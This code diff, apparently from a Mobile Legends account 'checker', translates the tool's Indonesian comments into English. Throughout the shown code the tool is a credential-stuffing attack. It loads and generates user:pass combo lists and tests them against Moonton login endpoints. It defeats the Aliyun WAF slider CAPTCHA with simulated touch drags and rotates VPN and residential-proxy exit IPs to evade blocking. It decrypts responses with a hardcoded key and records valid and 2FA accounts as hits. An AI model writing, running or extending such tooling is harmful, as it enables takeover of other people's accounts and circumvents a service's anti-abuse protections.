@@ -3,7 +3,7 @@
 #  MLBB Checker v9.0 VPN Edition — CloakBrowser 0.6.5 Keyless / System Chromium
 #
 #  Cross-platform : Windows, Linux, Termux (Native Bionic Chromium & proot-distro)
-#  Network mode   : VPN-First (koordinasi gate/cooldown/rotasi IP via --vpn-cmd / --vpn-wait)
+#  Network mode   : VPN-First (gate/cooldown/IP rotation coordination via --vpn-cmd / --vpn-wait)
 #  Slider solver  : CDP Touch Events (_human_drag + solve_waf)
 # ============================================================================
 import asyncio
@@ -60,7 +60,7 @@ def _cloak_cache_dir() -> str:
         return os.environ.get("CLOAKBROWSER_CACHE_DIR") or os.path.join(os.path.expanduser("~"), ".cloakbrowser")
 
 def activate_cloak_license(explicit_key: str = "") -> str:
-    """Aktifkan license key CloakBrowser secara ephemeral untuk sesi run ini saja."""
+    """Activate the CloakBrowser license key ephemerally for this run session only."""
     global _CONFIGURED_LICENSE_KEY, _ACTIVE_LICENSE_KEY, _LICENSE_SESSION_ACTIVE
     if explicit_key and explicit_key.strip():
         _CONFIGURED_LICENSE_KEY = explicit_key.strip()
@@ -76,7 +76,7 @@ def activate_cloak_license(explicit_key: str = "") -> str:
     return key
 
 def withdraw_cloak_license() -> None:
-    """Tarik license key & cache CloakBrowser dari device ini setelah run selesai."""
+    """Withdraw the CloakBrowser license key & cache from this device after the run ends."""
     global _ACTIVE_LICENSE_KEY, _LICENSE_SESSION_ACTIVE
     _ACTIVE_LICENSE_KEY = ""
     _LICENSE_SESSION_ACTIVE = False
@@ -133,7 +133,7 @@ def _find_system_chromium() -> str | None:
     return None
 
 def _acquire_instance_lock():
-    """Cegah 2 proses checker VPN berjalan bersamaan di mesin yang sama."""
+    """Prevent two VPN checker processes from running concurrently on the same machine."""
     import tempfile
     fh = None
     for lock_dir in (tempfile.gettempdir(), _script_dir):
@@ -145,7 +145,7 @@ def _acquire_instance_lock():
             fh = None
             continue
     if fh is None:
-        raise RuntimeError("Tidak dapat membuka file lock checker.")
+        raise RuntimeError("Unable to open checker lock file.")
     try:
         if os.name == 'nt':
             import msvcrt
@@ -177,7 +177,7 @@ def _acquire_instance_lock():
             fh.close()
         except Exception:
             pass
-        raise RuntimeError(f"Sudah ada instance browser.py aktif (PID {old_pid}). Hentikan dulu sebelum menjalankan yang baru.")
+        raise RuntimeError(f"Another browser.py instance is already active (PID {old_pid}). Stop it before starting a new one.")
 
 def _release_instance_lock(fh):
     if not fh:
@@ -334,15 +334,15 @@ if _PLAT['is_termux_native'] or not _CLOAKBROWSER_AVAILABLE:
         from playwright.async_api import async_playwright as _pw_check  # noqa: F401
     except ImportError:
         if _PLAT['is_termux_native']:
-            print("[!] Playwright belum terinstal di Termux. Jalankan: pip install playwright (atau gunakan proot-distro ubuntu)")
+            print("[!] Playwright is not installed in Termux. Run: pip install playwright (or use proot-distro ubuntu)")
         else:
-            print("[!] cloakbrowser/playwright belum terinstal: pip install cloakbrowser playwright")
+            print("[!] cloakbrowser/playwright not installed: pip install cloakbrowser playwright")
         sys.exit(1)
 
 try:
     from Crypto.Cipher import AES
 except ImportError:
-    print("[!] pycryptodome belum terinstal: pip install pycryptodome")
+    print("[!] pycryptodome is not installed: pip install pycryptodome")
     sys.exit(1)
 
 try:
@@ -382,9 +382,9 @@ DEVICES_FILE = os.path.join(BASE, 'devices.txt')
 os.makedirs(OUTPUT_DIR, exist_ok=True)
 
 LOGIN_PAGE   = 'https://mtacc.mobilelegends.com/v3.0/inapp/login-new'
-API_URL      = 'https://mtpassapi.mobilelegends.com/mpass'  # NOTE: tidak dipakai langsung; respons ditangkap via page.on("response")
+API_URL      = 'https://mtpassapi.mobilelegends.com/mpass'  # NOTE: not called directly; responses captured via page.on("response")
 
-# Kunci kriptografi Moonton (dari module 284 / checker.js)
+# Moonton cryptographic key (from module 284 / checker.js)
 AES_KEY = b'9eecd7fdd903ad7d009d281a91619639'
 
 # Telegram Config (Optional via ENV)
@@ -396,15 +396,15 @@ TG_ON    = bool(TG_TOKEN and TG_CHAT)
 HEADLESS             = True
 NUM_CONTEXTS         = 1
 TWO_TAB              = False
-MAX_WAF_RETRY        = 2   # FIX: 4→2; worst-case 1 new context per akun, bukan 2
-ACCOUNTS_PER_SESSION = 150  # FIX: 25→150; kurangi frekuensi full page reload (~17MB/reload)
+MAX_WAF_RETRY        = 2   # FIX: 4→2; worst-case 1 new context per account, not 2
+ACCOUNTS_PER_SESSION = 150  # FIX: 25→150; reduce full page reload frequency (~17MB/reload)
 DEBUG                = False
 PROXY_ENABLED        = False
 PROXY_FILE           = ''
 PROXY_TEST_TIMEOUT   = 15
 
-# FIX: Cache storage state browser agar aset CDN (alicdn, moontontech) tidak
-# di-download ulang tiap new_context. File dihapus otomatis jika sudah > 1 hari.
+# FIX: Cache browser storage state so CDN assets (alicdn, moontontech) are not
+# re-downloaded on every new_context. File is automatically removed after > 1 day.
 CACHE_STATE_FILE     = os.path.join(BASE, '.browser_vpn_cache_state.json')
 
 # Output files
@@ -522,7 +522,7 @@ _TOP_HITS = []
 _ANSI_RE = re.compile(r'\033\[[0-9;]*m')
 
 class SmartController:
-    """Otak utama stabilitas: telemetry rolling, AIMD worker governor, kalibrasi plateau, dan orkestrasi VPN/browser."""
+    """Core stability controller: rolling telemetry, AIMD worker governor, plateau calibration, and VPN/browser orchestration."""
     _LABELS = {
         'waf': ('WAF', 'Aliyun WAF/Slider'),
         'proxy': ('PROXY', 'Proxy Lag/Timeout'),
@@ -641,7 +641,7 @@ class SmartController:
     def resume(self, now_t: float | None = None):
         t = time.monotonic() if now_t is None else now_t
         self._prune(t)
-        # Kalibrasi plateau bila beberapa node berturut-turut sehat di rate konsisten
+        # Calibrate plateau when multiple consecutive nodes stay healthy at a consistent rate
         n_el = t - self.node_start_t
         if n_el >= 18.0 and self.node_checks >= 12 and self.session_peak > 0:
             n_rate, n_waf, _ = self.current_node_summary(t)
@@ -725,9 +725,9 @@ class SmartController:
     def _dominant(self, by_kind: dict[str, float]) -> tuple[str, str, int]:
         tot = sum(by_kind.values())
         if tot < 1.5:
-            return 'SLOW', 'Throughput Rendah', 0
+            return 'SLOW', 'Low Throughput', 0
         k, v = max(by_kind.items(), key=lambda kv: kv[1])
-        tag, desc = self._LABELS.get(k, ('SLOW', 'Throughput Rendah'))
+        tag, desc = self._LABELS.get(k, ('SLOW', 'Low Throughput'))
         return tag, desc, int(v * 100 / tot)
 
     def evaluate(self, now_t: float | None = None) -> tuple[bool, str, str, int, float, float]:
@@ -779,12 +779,12 @@ class SmartController:
     def decide_action(self, avail_mb: float, can_rotate_vpn: bool, ctx_age: int,
                       is_recycling: bool, now_t: float | None = None,
                       ram_floor_mb: float = 360.0) -> tuple[str, dict]:
-        """Satu keputusan terpusat per tick: RECYCLE_BROWSER / ROTATE_VPN / SCALE_UP / NONE."""
+        """Single centralized decision per tick: RECYCLE_BROWSER / ROTATE_VPN / SCALE_UP / NONE."""
         t = time.monotonic() if now_t is None else now_t
         is_drop, tag, _, _, cur_r, peak_r = self.evaluate(t)
         n_out, waf_r, tmo_r, lock_r = self._window_ratios(t)
 
-        # Global cooldown antar aksi berat
+        # Global cooldown between heavy actions
         if (t - self.last_action_t) < 6.0:
             return 'NONE', {}
 
@@ -798,7 +798,7 @@ class SmartController:
                 why_rec = f"RAM {int(avail_mb)}MB" if (avail_mb > 0 and avail_mb < ram_floor_mb) else (tag if is_drop else 'ctx_age')
                 return 'RECYCLE_BROWSER', {'cur_r': cur_r, 'peak_r': peak_r, 'reason': why_rec}
 
-        # Degradasi VPN / WAF berat setelah cukup sampel -> rotasi VPN (hindari rotasi tiap 40s)
+        # Severe VPN/WAF degradation after enough samples -> rotate VPN (avoid rotating every 40s)
         if can_rotate_vpn and (t - self.pause_until_t) >= 22.0 and (t - self.last_heal_t) >= 45.0:
             bad_stat = (n_out >= 16 and (waf_r + tmo_r) >= 0.65)
             heal_drop, _, _, _ = self.should_auto_heal(t)
@@ -806,7 +806,7 @@ class SmartController:
                 why = f"WAF/TMO {int((waf_r+tmo_r)*100)}%" if bad_stat else f"{cur_r:.2f}/{peak_r:.2f}/s ({tag})"
                 return 'ROTATE_VPN', {'tag': tag, 'cur_r': cur_r, 'peak_r': peak_r, 'reason': why}
 
-        # Kondisi sehat & masih di bawah max_workers -> coba scale up +1 bertahap
+        # Healthy state & still below max_workers -> try gradual +1 scale up
         if (
             self.auto_scale
             and self.target_workers < self.max_workers
@@ -1046,7 +1046,7 @@ def render_dashboard(force: bool = False):
             (f" {c(GREEN)}{D_TRI} Valid{W}",     f"{c(GREEN)}{stats['valid']:>5,}{W}  {c(GRAY)}({v_rate_ck:4.1f}%){W}",
              f" {c(CYAN)}{D_CDIA} Workers{W}",  f"{c(CYAN)}{w_live}/{w_tot}{W} {c(GRAY)}({streams} st){W}"),
             (f" {c(RED)}{D_TRI} Invalid{W}",     f"{c(RED)}{stats['invalid']:>5,}{W}  {c(GRAY)}({i_pct:4.1f}%){W}",
-             f" {c(CYAN)}{D_DOT} Bandwith{W}",   bw_txt),
+             f" {c(CYAN)}{D_DOT} Bandwidth{W}",  bw_txt),
             (f" {c(GOLD)}{D_DIA} 2FA / OTP{W}",  f"{c(GOLD)}{stats['otp']:>5,}{W}  {c(GRAY)}({o_rate_ck:4.1f}%){W}",
              f" {c(GREEN)}{D_TRI} Speed{W}",    f"{c(GREEN)}{rate:.1f}/s{W}"),
             (f" {c(GRAY)}{D_CDIA} Error{W}",     f"{c(GRAY)}{stats['error']:>5,}{W}  {c(GRAY)}({e_pct:4.1f}%){W}",
@@ -1220,14 +1220,14 @@ def print_hit(email, password, d, info=None):
 
 # ── Cryptography & Payload Parsing (checker.js 1:1) ─────────────────────────
 def decrypt_payload(b64_str: str) -> str:
-    """Port 1:1 fungsi decryptPayload dari checker.js.
+    """1:1 port of decryptPayload from checker.js.
     
-    Format ciphertext dari Moonton:
-      - byte terakhir = jumlah padding yang ditambahkan (bukan PKCS7 standar,
-        tapi skema custom: flag byte di-append setelah ciphertext)
-      - body = raw[:-1] (ciphertext AES tanpa flag byte)
-      - setelah decrypt: potong (16 - flag) % 16 byte dari belakang
-    Guard: pastikan body merupakan kelipatan 16 sebelum decrypt.
+    Moonton ciphertext format:
+      - last byte = added padding count (custom scheme, not standard PKCS7:
+        flag byte appended after ciphertext)
+      - body = raw[:-1] (AES ciphertext without flag byte)
+      - after decrypt: strip (16 - flag) % 16 trailing bytes
+    Guard: ensure body length is a multiple of 16 before decrypt.
     """
     try:
         if not b64_str:
@@ -1235,17 +1235,17 @@ def decrypt_payload(b64_str: str) -> str:
         raw = base64.b64decode(b64_str)
         if len(raw) < 2:
             return ""
-        flag = raw[-1]           # byte terakhir = padding count hint
+        flag = raw[-1]           # last byte = padding count hint
         if flag > 16:
             return ""
-        body = raw[:-1]          # sisa = ciphertext murni
-        # Ciphertext AES-CBC harus kelipatan 16
+        body = raw[:-1]          # remainder = pure ciphertext
+        # AES-CBC ciphertext must be a multiple of 16 bytes
         if len(body) == 0 or len(body) % 16 != 0:
             dbg(f"decrypt_payload: bad body length {len(body)}")
             return ""
         cipher = AES.new(AES_KEY, AES.MODE_CBC, iv=b'\x00' * 16)
         pt = cipher.decrypt(body)
-        # Hitung berapa byte hasil padding yang perlu dipotong
+        # Compute how many padding bytes to trim
         pad_cut = (16 - flag) % 16
         n = len(pt) - pad_cut
         if n <= 0:
@@ -1257,7 +1257,7 @@ def decrypt_payload(b64_str: str) -> str:
         return ""
 
 def classify(j: dict | None) -> str:
-    """Klasifikasi status response berdasarkan kode error Moonton."""
+    """Classify response status based on Moonton error codes."""
     if not j:
         return 'WAF'
     if j.get('__waf'):
@@ -1311,7 +1311,7 @@ def _norm_combo_key(u: str, p: str) -> str:
     return f"{u.strip().lower()}:{p}"
 
 def load_done() -> set[str]:
-    """Resume: kumpulkan pasangan user:pass yang sudah selesai dari output files."""
+    """Resume: collect already-processed user:pass pairs from output files."""
     done = set()
     for fn in (FILES['VALID'], FILES['OTP'], FILES['INVALID'], '.done_valid.txt'):
         fp = os.path.join(OUTPUT_DIR, fn)
@@ -1354,7 +1354,7 @@ def load_combos(path: str) -> list[tuple[str, str]]:
     out = []
     seen = set()
     if not os.path.exists(path):
-        p_out(f"{R}[!] File tidak ditemukan: {path}{W}")
+        p_out(f"{R}[!] File not found: {path}{W}")
         sys.exit(1)
     with open(path, 'r', encoding='utf-8', errors='ignore') as f:
         for ln in f:
@@ -1482,14 +1482,14 @@ def generate_combo(count: int) -> str:
 
     with open(out_file, 'w', encoding='utf-8') as f:
         f.write('\n'.join(lines) + '\n')
-    p_out(f"{c(GREEN)}[*] Generated {len(lines):,} combo (dari {len(names)} pool nama) → {shortpath(out_file)}{W}")
+    p_out(f"{c(GREEN)}[*] Generated {len(lines):,} combos (from {len(names)} name pool) → {shortpath(out_file)}{W}")
     return out_file
 
 # ── DataImpulse Proxy & Region Rotation (checker.js 1:1) ─────────────────────
-# Urutan: region Asia-SEA dulu (paling stabil untuk MLBB), baru sisanya
-# Jangan masukkan negara yang selalu ERR_TUNNEL (AF, AX, AL, DZ, AD, AI, AO, dll)
+# Order: Asia-SEA regions first (most stable for MLBB), then the rest
+# Exclude countries that always return ERR_TUNNEL (AF, AX, AL, DZ, AD, AI, AO, etc.)
 DATAIMPULSE_REGIONS = ['sg', 'my', 'id', 'jp', 'kr', 'hk', 'tw', 'th']
-# Negara yang terbukti ERR_TUNNEL → di-skip saat rotasi
+# Countries proven to ERR_TUNNEL → skipped during rotation
 _TUNNEL_BLACKLIST = {
     'af','ax','al','dz','ad','ai','ao','aq','am','aw','az',
     'bs','bh','bd','bb','by','bz','bj','bt','bo','ba',
@@ -1505,8 +1505,8 @@ _TUNNEL_BLACKLIST = {
 region_counter = 0
 session_counter = 0
 cached_countries = None
-# FIX: Lock diinisialisasi lazy di dalam event loop (bukan module-level) untuk
-# kompatibilitas Python 3.9 ke bawah yang tidak boleh buat Lock di luar event loop.
+# FIX: Lazy-initialize Lock inside the event loop (not module-level) for
+# Python 3.9 and older compatibility, which forbids creating a Lock outside an event loop.
 _rotation_lock: asyncio.Lock | None = None
 
 def _get_rotation_lock() -> asyncio.Lock:
@@ -1560,12 +1560,12 @@ def parse_dataimpulse_user(user_str: str) -> tuple[str, list[str]]:
     return token, (regions if regions else DATAIMPULSE_REGIONS)
 
 def rotated_user(base_user: str, server: str = '', session_id: str = '') -> dict:
-    """FIX: region_counter & session_counter diproteksi. Mendukung sticky session_id."""
+    """FIX: Protect region_counter & session_counter. Supports sticky session_id."""
     global region_counter, session_counter
     if not base_user:
         return {'user': '', 'region': 'DIRECT', 'countryName': 'Direct', 'session': ''}
     
-    # KETAT: Rotasi username & negara HANYA untuk proxy DataImpulse (__cr. atau domain dataimpulse)
+    # STRICT: Username & country rotation ONLY for DataImpulse proxies (__cr. or dataimpulse domain)
     is_dataimpulse = ('__cr.' in base_user) or ('dataimpulse' in str(server).lower())
     if not is_dataimpulse:
         return {
@@ -1583,14 +1583,14 @@ def rotated_user(base_user: str, server: str = '', session_id: str = '') -> dict
     c_map, all_codes = c_data['map'], c_data['codes']
     token, regions = parse_dataimpulse_user(base_user)
 
-    # Bangun pool: region dari username → DATAIMPULSE_REGIONS → all_codes, skip blacklist
+    # Build pool: username regions → DATAIMPULSE_REGIONS → all_codes, skip blacklist
     pool = (
         [r for r in regions if r not in _TUNNEL_BLACKLIST] +
         [r for r in DATAIMPULSE_REGIONS if r not in regions and r not in _TUNNEL_BLACKLIST] +
         [r for r in all_codes if r not in regions and r not in DATAIMPULSE_REGIONS and r not in _TUNNEL_BLACKLIST]
     )
     if not pool:
-        pool = list(DATAIMPULSE_REGIONS) or ['sg', 'my']  # fallback tanpa menghapus _TUNNEL_BLACKLIST
+        pool = list(DATAIMPULSE_REGIONS) or ['sg', 'my']  # fallback without clearing _TUNNEL_BLACKLIST
     if session_id:
         explicit_regs = [r for r in regions if r not in _TUNNEL_BLACKLIST]
         fast_pool = explicit_regs or [r for r in DATAIMPULSE_REGIONS if r not in _TUNNEL_BLACKLIST] or pool
@@ -1608,22 +1608,22 @@ def rotated_user(base_user: str, server: str = '', session_id: str = '') -> dict
     }
 
 async def rotated_user_async(base_user: str, server: str = '', session_id: str = '') -> dict:
-    """FIX: Versi async dari rotated_user() dengan lock untuk proteksi race condition."""
+    """FIX: Async version of rotated_user() with lock for race-condition protection."""
     async with _get_rotation_lock():
         return rotated_user(base_user, server, session_id)
 
 # ── General Proxy Parsing (Universal Multi-Format Support) ─────────────────
 def parse_proxy(raw: str):
-    """Mengembalikan dict proxy untuk Playwright/CloakBrowser.
-    Mendukung jenis: HTTP, HTTPS, SOCKS5, SOCKS5H, SOCKS4, SOCKS4A.
-    Mendukung format:
+    """Return a proxy dict for Playwright/CloakBrowser.
+    Supports types: HTTP, HTTPS, SOCKS5, SOCKS5H, SOCKS4, SOCKS4A.
+    Supports formats:
       - scheme://[user:pass@]host:port
       - host:port
-      - host:port:user:pass (format DataImpulse / Webshare / generic dump)
+      - host:port:user:pass (DataImpulse / Webshare / generic dump format)
       - user:pass:host:port
       - user:pass@host:port
       - host:port:user
-    Pembersihan otomatis: tab, koma, spasi, kutip, tanda pagar.
+    Auto-cleanup: tabs, commas, spaces, quotes, hash comments.
     """
     try:
         raw = (raw or '').strip().strip('"').strip("'")
@@ -1633,7 +1633,7 @@ def parse_proxy(raw: str):
         if not raw:
             return None
 
-        # Bersihkan pemisah tab (jangan hapus spasi dalam password, jangan ubah koma __cr.sg,my)
+        # Clean tab separators (preserve spaces in passwords, preserve commas in __cr.sg,my)
         raw = raw.replace('\t', ':').strip()
         if ':' not in raw and ',' in raw:
             raw = raw.replace(',', ':')
@@ -1655,7 +1655,7 @@ def parse_proxy(raw: str):
         user, pwd = None, None
         host, port = None, None
 
-        # Cek format host:port:user:pass tanpa merusak '@' di dalam password (termasuk [ipv6]:port:user:pass)
+        # Check host:port:user:pass format without breaking '@' in password (including [ipv6]:port:user:pass)
         pre_c = raw.split(':')
         is_colon_4_host_first = (
             '[' not in raw
@@ -1777,7 +1777,7 @@ def _probe_ok_http_code(code: int) -> bool:
     return 100 <= int(code) < 500 and int(code) not in (400, 402, 403, 405, 407, 429)
 
 async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str, int]:
-    """Uji konektivitas & RTT latency (ms) proxy langsung ke API Moonton."""
+    """Test direct proxy connectivity & RTT latency (ms) to Moonton API."""
     probe_timeout = float(timeout_s) if timeout_s else PROXY_API_PROBE_TIMEOUT
     try:
         server = proxy.get('server', '')
@@ -1944,7 +1944,7 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
             timeout=probe_timeout + 1.5,
         )
         if code == 407:
-            return False, "407 TRAFFIC_EXHAUSTED (Kuota habis)", ms
+            return False, "407 TRAFFIC_EXHAUSTED (Quota exhausted)", ms
         if not _probe_ok_http_code(code):
             return False, f"HTTP {code} Proxy Error", ms
         return True, f"OK ({ms}ms)", ms
@@ -1954,7 +1954,7 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
         msg = str(e)
         mlow = msg.lower()
         if any(k in mlow for k in ('407', 'traffic_exhausted', 'unauthorized')):
-            return False, "407 TRAFFIC_EXHAUSTED (Kuota DataImpulse habis)", 99999
+            return False, "407 TRAFFIC_EXHAUSTED (DataImpulse quota exhausted)", 99999
         elif 'socks5 auth failed' in mlow:
             return False, "SOCKS5 Auth Failed", 99999
         elif any(k in mlow for k in ('tunnel', 'connection refused', 'connection reset')):
@@ -1969,7 +1969,7 @@ async def test_proxy(proxy: dict, browser=None) -> tuple[bool, str]:
     return ok, reason
 
 async def test_proxies(raw_proxies, browser=None, concurrency=16, timeout_s: float = 0, max_ping_ms: int = 0):
-    """Uji ping proxy langsung ke API Moonton, buang yang mati/latency abnormal, dan urutkan tercepat."""
+    """Ping-test proxies directly against Moonton API, drop dead/high-latency ones, and sort fastest first."""
     ping_cap = int(max_ping_ms) if max_ping_ms else MAX_PROXY_PING_MS
     parsed = [(r, parse_proxy(r)) for r in raw_proxies]
     valid_entries = [(idx, raw, p) for idx, (raw, p) in enumerate(parsed, 1) if p]
@@ -2010,9 +2010,9 @@ async def test_proxies(raw_proxies, browser=None, concurrency=16, timeout_s: flo
     if len(fast) < min(10, len(live)):
         fast = live[:min(10, len(live))]
     for ms, idx, raw, p in live[len(fast):]:
-        p_out(f" {c(GOLD)}[SLOW]{W} [{idx:>3}/{len(parsed)}] {safe_proxy_str(p)} -> {ms}ms > {cutoff_ms}ms (dibuang)")
+        p_out(f" {c(GOLD)}[SLOW]{W} [{idx:>3}/{len(parsed)}] {safe_proxy_str(p)} -> {ms}ms > {cutoff_ms}ms (dropped)")
 
-    # Perbarui DATAIMPULSE_REGIONS hanya dengan max 12 negara tercepat hasil ping ke API Moonton
+    # Update DATAIMPULSE_REGIONS using only up to 12 fastest countries from Moonton API ping results
     fast_ccs = []
     for ms, _, _, p in fast:
         usr = p.get('username') or ''
@@ -2037,7 +2037,7 @@ async def test_proxies(raw_proxies, browser=None, concurrency=16, timeout_s: flo
 
     good = [(raw, p) for _, _, raw, p in fast]
     p_out(
-        f" {c(GREEN)}[ OK ]{W} {len(good)}/{len(probe_targets)} proxy lolos filter ping API "
+        f" {c(GREEN)}[ OK ]{W} {len(good)}/{len(probe_targets)} proxies passed API ping filter "
         f"(best: {fast[0][0]}ms, median: {median_ms}ms, cutoff: {cutoff_ms}ms)"
     )
     return good
@@ -2180,7 +2180,7 @@ async def _solve_waf_impl(page, ctx) -> bool:
         return True
 
     box = None
-    for _ in range(25):  # hingga 5.0s tunggu slider Aliyun ter-mount
+    for _ in range(25):  # wait up to 5.0s for Aliyun slider to mount
         try:
             box = await page.evaluate(_SLIDER_BOX_JS)
         except Exception:
@@ -2191,7 +2191,7 @@ async def _solve_waf_impl(page, ctx) -> bool:
     if not box:
         return False
 
-    # Coba hingga 2x dengan re-measure box agar cepat fail-over saat IP kotor
+    # Try up to 2x with box re-measurement for fast fail-over on dirty IPs
     for mult in (1.0, 0.96):
         if mult != 1.0:
             try:
@@ -2247,7 +2247,7 @@ async def _solve_waf_impl(page, ctx) -> bool:
     return False
 
 async def fetch_public_ip(timeout_s: float = 3.0) -> str:
-    """Ambil public exit IP lewat VPN aktif (validasi IPv4/IPv6 murni stdlib)."""
+    """Fetch public exit IP via active VPN (pure stdlib IPv4/IPv6 validation)."""
     import ipaddress
     endpoints = (
         'https://api.ipify.org',
@@ -2302,7 +2302,7 @@ def _find_openvpn_bin() -> str | None:
     return None
 
 async def _probe_direct_moonton_ms(timeout_s: float = 6.0) -> tuple[bool, str, int]:
-    """Uji konektivitas internet + latensi API Moonton lewat interface jaringan/VPN aktif."""
+    """Test internet connectivity + Moonton API latency through the active network/VPN interface."""
     loop = asyncio.get_running_loop()
     def _do():
         t0 = time.perf_counter()
@@ -2336,7 +2336,7 @@ async def _probe_direct_moonton_ms(timeout_s: float = 6.0) -> tuple[bool, str, i
         return False, str(e)[:48] or "Connection failed", 99999
 
 def _resolve_host_ipv4(host: str) -> str:
-    """Resolve hostname/URL Induk menjadi IPv4 untuk bypass route non-tunnel."""
+    """Resolve Induk hostname/URL to IPv4 for non-tunnel bypass routing."""
     raw = (host or '').strip()
     if not raw:
         return ''
@@ -2461,7 +2461,7 @@ def _write_json_atomic(path: str, data: dict):
 
 
 class VpnCoordinator:
-    """Koordinasi VPN shared exit-IP antar worker (cooldown / --vpn-cmd / --vpn-wait / --vpn-ovpn-dir)."""
+    """Coordinate shared exit-IP VPN across workers (cooldown / --vpn-cmd / --vpn-wait / --vpn-ovpn-dir)."""
     def __init__(self, vpn_cmd: str = '', vpn_wait: bool = False, waf_threshold: int = 5,
                  waf_cooldown: float = 25.0, rotate_every: int = 0, ip_check: bool = True,
                  current_ip: str = 'unknown', ovpn_dir: str = '', ovpn_auth: str = '',
@@ -2499,7 +2499,7 @@ class VpnCoordinator:
                 if os.path.isdir(cand_base):
                     d_abs = os.path.abspath(cand_base)
             if not os.path.isdir(d_abs):
-                raise RuntimeError(f"Folder .ovpn tidak ditemukan: {d_abs}")
+                raise RuntimeError(f".ovpn folder not found: {d_abs}")
             self.ovpn_dir = d_abs
 
             def _scan_dir_auth(folder_p: str) -> str:
@@ -2538,14 +2538,14 @@ class VpnCoordinator:
                     if item:
                         self.ovpn_files.append(item)
             if not self.ovpn_files:
-                raise RuntimeError(f"Tidak ada file *.ovpn di folder: {d_abs}")
+                raise RuntimeError(f"No *.ovpn files found in folder: {d_abs}")
             self.ovpn_bin = _find_openvpn_bin()
             if not self.ovpn_bin:
-                raise RuntimeError("Binary openvpn tidak ditemukan. Install OpenVPN dulu.")
+                raise RuntimeError("openvpn binary not found. Please install OpenVPN first.")
             if not self.ovpn_auth:
                 self.ovpn_auth = _scan_dir_auth(d_abs)
             elif not os.path.isfile(self.ovpn_auth):
-                raise RuntimeError(f"File auth OpenVPN tidak ditemukan: {self.ovpn_auth}")
+                raise RuntimeError(f"OpenVPN auth file not found: {self.ovpn_auth}")
             if top_ovpns and self.ovpn_auth:
                 for ovp in top_ovpns:
                     self.ovpn_auth_map[ovp] = self.ovpn_auth
@@ -2563,7 +2563,7 @@ class VpnCoordinator:
 
     @staticmethod
     def _parse_linux_default_route(route_out: str) -> tuple[str, str]:
-        """Ekstrak (dev, gw) rute default non-tunnel Linux untuk policy routing anti putus SSH."""
+        """Extract non-tunnel Linux default route (dev, gw) for anti-SSH-disconnect policy routing."""
         for ln in (route_out or '').splitlines():
             parts = ln.split()
             if not parts or parts[0] != 'default':
@@ -2575,7 +2575,7 @@ class VpnCoordinator:
         return '', ''
 
     async def _preserve_linux_vps_routes(self):
-        """Pasang policy routing (table 100) agar SSH/incoming ke IP asli VPS tetap hidup saat OpenVPN mengubah default route."""
+        """Install policy routing (table 100) so SSH/incoming traffic to the VPS real IP stays alive when OpenVPN updates the default route."""
         if os.name == 'nt' or not sys.platform.startswith('linux') or _PLAT['is_android']:
             return
         if hasattr(os, 'geteuid') and os.geteuid() != 0:
@@ -2644,17 +2644,17 @@ class VpnCoordinator:
                 await _run_ip('rule', 'del', 'from', f'{ip_addr}/32', 'table', '100')
                 rc_r, _ = await _run_ip('rule', 'add', 'from', f'{ip_addr}/32', 'table', '100', 'priority', '100')
                 if rc_r == 0:
-                    p_out(f"{c(GRAY)}[*] Policy route VPS/SSH aktif: {ip_addr} -> {dev} (table 100) ✓{W}")
+                    p_out(f"{c(GRAY)}[*] VPS/SSH policy route active: {ip_addr} -> {dev} (table 100) ✓{W}")
             if self.induk_host:
                 induk_ip = _resolve_host_ipv4(self.induk_host)
                 if induk_ip:
                     await _run_ip(*_build_induk_bypass_route_cmd(induk_ip, dev, gw))
-                    p_out(f"{c(GRAY)}[*] Bypass route Induk aktif: {induk_ip}/32 -> {dev} ✓{W}")
+                    p_out(f"{c(GRAY)}[*] Induk bypass route active: {induk_ip}/32 -> {dev} ✓{W}")
         except Exception as exc:
             dbg(f"preserve_linux_vps_routes note: {exc}")
 
     async def _cleanup_win_ovpn_state(self):
-        """Bersihkan sisa IP/route OpenVPN yang tertinggal jika proses sebelumnya ter-kill paksa."""
+        """Clean up leftover OpenVPN IP/routes if a previous process was force-killed."""
         if os.name != 'nt':
             return
         ps_cmd = (
@@ -2855,7 +2855,7 @@ class VpnCoordinator:
             cfg = self._pick_next_ovpn()
         self.cur_ovpn_cfg = cfg
         if not os.path.isfile(cfg):
-            return False, f"Config hilang: {os.path.basename(cfg)}"
+            return False, f"Missing config: {os.path.basename(cfg)}"
         mgmt_port = 0
         try:
             import socket
@@ -2914,8 +2914,8 @@ class VpnCoordinator:
         if not ok:
             await self.stop_ovpn()
             if time.monotonic() >= deadline:
-                return False, f"Timeout handshake OpenVPN ({int(timeout_s)}s)"
-            return False, last_line or f"OpenVPN gagal konek ({os.path.basename(cfg)})"
+                return False, f"OpenVPN handshake timeout ({int(timeout_s)}s)"
+            return False, last_line or f"OpenVPN failed to connect ({os.path.basename(cfg)})"
         # Drain stdout asynchronously so OpenVPN never blocks on full pipe buffer
         async def _drain():
             try:
@@ -2942,7 +2942,7 @@ class VpnCoordinator:
         return True, os.path.basename(cfg)
 
     async def _ensure_warp_off(self) -> bool:
-        """Putuskan Cloudflare WARP sementara agar interface metric & DNS-nya tidak membajak OpenVPN."""
+        """Temporarily disconnect Cloudflare WARP so its interface metric & DNS do not hijack OpenVPN."""
         if getattr(self, '_warp_disconnected_by_us', False):
             return False
         wcli = _find_warp_cli()
@@ -2956,7 +2956,7 @@ class VpnCoordinator:
             out_b, _ = await asyncio.wait_for(proc.communicate(), timeout=5.0)
             out_s = (out_b or b'').decode('utf-8', errors='ignore').lower()
             if 'connected' in out_s and 'disconnected' not in out_s:
-                p_out(f"{c(GOLD)}[*] Cloudflare WARP aktif terdeteksi -> memutuskan sementara agar tidak bentrok dengan OpenVPN...{W}")
+                p_out(f"{c(GOLD)}[*] Active Cloudflare WARP detected -> temporarily disconnecting to avoid OpenVPN conflict...{W}")
                 p2 = await asyncio.create_subprocess_exec(
                     wcli, 'disconnect',
                     stdout=asyncio.subprocess.DEVNULL, stderr=asyncio.subprocess.DEVNULL,
@@ -2981,7 +2981,7 @@ class VpnCoordinator:
                     stdout=asyncio.subprocess.DEVNULL, stderr=asyncio.subprocess.DEVNULL,
                 )
                 await asyncio.wait_for(p2.wait(), timeout=6.0)
-                p_out(f"{c(GRAY)}[*] Cloudflare WARP disambungkan kembali ✓{W}")
+                p_out(f"{c(GRAY)}[*] Cloudflare WARP reconnected ✓{W}")
             except Exception:
                 pass
 
@@ -3021,14 +3021,14 @@ class VpnCoordinator:
             pass
 
